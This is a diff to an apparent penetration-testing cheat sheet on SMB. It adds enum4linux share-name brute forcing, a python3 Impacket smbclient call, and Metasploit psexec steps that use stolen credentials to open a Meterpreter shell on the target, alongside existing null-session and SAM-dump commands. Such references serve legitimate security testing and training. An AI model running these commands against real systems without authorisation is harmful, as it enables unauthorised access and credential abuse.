@@ -44,9 +44,14 @@ $ nmap x.x.x.x -v -p 139,445 --script=exampleScript1.nse,exampleScript2.nse
 ```
 
 ### Enum4linux
+
+All simple checks:
 ```
 enum4linux -a x.x.x.x
 ```
+
+Brute force guessing for share names:
+`enum4linux -s /usr/share/enum4linux/share-list.txt x.x.x.x`
 
 ### SMBmap
 
@@ -85,8 +90,9 @@ $ smbget -R smb://x.x.x.x/Folder/ -U Username
 ### Impacket 
 
 ```
-/usr/share/doc/python3-impacket/examples/smbclient.py username@x.x.x.x
+python3 /usr/share/doc/python3-impacket/examples/smbclient.py username@x.x.x.x
 ```
+
 ```
 python3 samdump.py SMB x.x.x.x
 ```
@@ -120,4 +126,17 @@ $ crackmapexec smb x.x.x.x --pass-pol -u '' -p ''
 Attempt an null connection:
 ```
 $ polenum -u '' -p '' -d x.x.x.x
+```
+
+### Metasploit
+
+If you have user credentials, you can use them to get a Meterpreter shell on the machine running smb:
+
+```
+msf6 > use exploit/windows/smb/psexec
+msf6 > set RHOSTS x.x.x.x
+msf6 > set SMBUser <username>
+msf6 > set SMBPass <password>
+msf6 > set RPORT <default_is_445>
+msf6 > run
 ```
